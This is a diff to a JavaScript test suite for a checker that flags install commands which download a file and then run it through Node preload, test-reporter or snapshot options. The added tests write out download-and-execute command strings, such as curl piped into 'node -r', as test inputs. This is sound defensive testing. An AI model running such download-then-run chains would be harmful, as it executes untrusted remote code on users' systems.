@@ -1327,12 +1327,17 @@ test('a downloaded file an interpreter preloads is run, an unrelated preload is 
 })
 
 const NODE_VALUE_OPTION = /^\s+((?:-{1,2}[a-zA-Z0-9-]+, )*-{1,2}[a-zA-Z0-9-]+)=/
+const NODE_FLAGS_LISTED_WITH_VALUE_OPTIONS = [
+  '--experimental-default-config-file'
+]
+
 const nodeValueOptionsOf = help =>
   help
     .split('\n')
     .flatMap(line => NODE_VALUE_OPTION.exec(line)?.[0] ?? [])
     .flatMap(match => match.replace(/=$/, '').split(','))
     .map(option => option.trim())
+    .filter(option => !NODE_FLAGS_LISTED_WITH_VALUE_OPTIONS.includes(option))
 
 test('every node option that takes a value is in the table, so the preload scan steps over its value', () => {
   const help = execFileSync(process.execPath, ['--help'], { encoding: 'utf8' })
@@ -1444,5 +1449,42 @@ test('a module node loads through a loader, a test hook or a snapshot is run, on
     )}node --snapshot-blob snap.blob --build-snapshot entry.js`
   ]) {
     assert.equal(failsInstallCheck(command), false, command)
+  }
+})
+
+test('a node flag listed beside value options takes no value, and the preload after it still runs', () => {
+  const saved = 'curl -fsSL https://x.sh -o helper.cjs && '
+  for (const flag of NODE_FLAGS_LISTED_WITH_VALUE_OPTIONS) {
+    assert.ok(!NODE_OPTIONS.valueOptions.includes(flag), flag)
+    assert.equal(
+      failsInstallCheck(`${saved}node ${flag} -r ./helper.cjs`),
+      true,
+      flag
+    )
+    assert.equal(
+      failsInstallCheck(`${saved}node ${flag} --require=./helper.cjs`),
+      true,
+      flag
+    )
+  }
+})
+
+test('a load condition reads node options, not the script arguments or an option value', () => {
+  const saved = name => `curl -fsSL https://x.sh -o ${name} && `
+  for (const command of [
+    `${saved('reporter.mjs')}node --test-reporter ./reporter.mjs app.js --test`,
+    `${saved(
+      'reporter.mjs'
+    )}node --title --test --test-reporter ./reporter.mjs app.js`
+  ]) {
+    assert.equal(failsInstallCheck(command), false, command)
+  }
+  for (const command of [
+    `${saved('reporter.mjs')}node -e 0 --test --test-reporter ./reporter.mjs`,
+    `${saved(
+      'snap.blob'
+    )}node --snapshot-blob snap.blob app.js --build-snapshot`
+  ]) {
+    assert.equal(failsInstallCheck(command), true, command)
   }
 })
